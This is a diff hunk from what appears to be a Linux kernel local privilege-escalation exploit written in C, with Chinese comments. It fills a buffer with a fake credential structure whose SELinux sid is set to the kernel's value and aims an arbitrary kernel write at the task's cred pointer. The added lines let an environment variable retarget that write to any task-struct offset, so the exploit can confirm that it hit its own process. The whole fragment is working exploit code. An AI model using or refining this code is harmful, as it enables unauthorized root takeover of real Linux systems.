@@ -2863,8 +2863,13 @@ static void stamp_waiter(void)
                 *(uint32_t *)(buf + 0xF4) = 1;                                    /* tss->sid = SECINITSID_KERNEL */
                 *(uint64_t *)(buf + 0x78) = _bufa + 0xF0UL;                       /* cred->security */
                 *(uint64_t *)(buf + 0x80) = _fakec;                               /* 写入值 */
-                *(uint64_t *)(buf + 0x90) = (uint64_t)g_task
-                    + (getenv("G12_CRED_REAL") ? 0x7f0ULL : 0x7f8ULL);            /* 写入目标 */
+                /* ★A621: G12_TGT_REL 可把目标改成 task 上任意偏移（例如 comm=0x8B8）——
+                 * 写入值 a _bufa 是指针字节，落地后 /proc/<pid>/comm 会从 "glfZ" 变成乱码，
+                 * 以此判定"被写的 task 是否就是本进程"。 */
+                *(uint64_t *)(buf + 0x90) = getenv("G12_TGT_REL")
+                    ? ((uint64_t)g_task + (uint64_t)strtoull(getenv("G12_TGT_REL"), NULL, 0))
+                    : ((uint64_t)g_task
+                        + (getenv("G12_CRED_REAL") ? 0x7f0ULL : 0x7f8ULL));
                 { char _cb9[144]; snprintf(_cb9, sizeof _cb9, "fakecredlow cred=%llx tss=%llx tgt=%llx",
                     (unsigned long long)_fakec, (unsigned long long)(_bufa + 0xF0UL),
                     (unsigned long long)((uint64_t)g_task + (getenv("G12_CRED_REAL") ? 0x7f0ULL : 0x7f8ULL)));
